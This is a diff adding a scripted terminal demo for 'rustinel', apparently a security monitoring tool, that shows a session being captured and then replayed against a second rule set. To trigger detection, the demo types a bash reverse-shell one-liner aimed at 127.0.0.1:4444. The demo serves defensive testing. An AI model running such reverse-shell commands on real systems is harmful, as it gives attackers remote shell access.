@@ -1,0 +1,24 @@
+# Test rules with replay: record once, then try a second rule set on the recording.
+pane 112 27 rustinel :: bash
+pane 112 8 another terminal :: bash
+sleep 1
+show
+sleep 0.4
+0 type sudo ./rustinel capture --output captures/session.ndjson
+0 wait press Ctrl\+C
+sleep 1.2
+1 type whoami
+sleep 1
+1 type bash -c 'bash -i >& /dev/tcp/127.0.0.1/4444 0>&1'
+sleep 1.6
+0 key c
+0 wait \$ $
+sleep 1.5
+0 key l
+0 type ./rustinel replay captures/session.ndjson
+0 wait \$ $
+sleep 3
+0 key l
+0 type ./rustinel replay captures/session.ndjson --config candidate.toml
+0 wait \$ $
+sleep 2.5
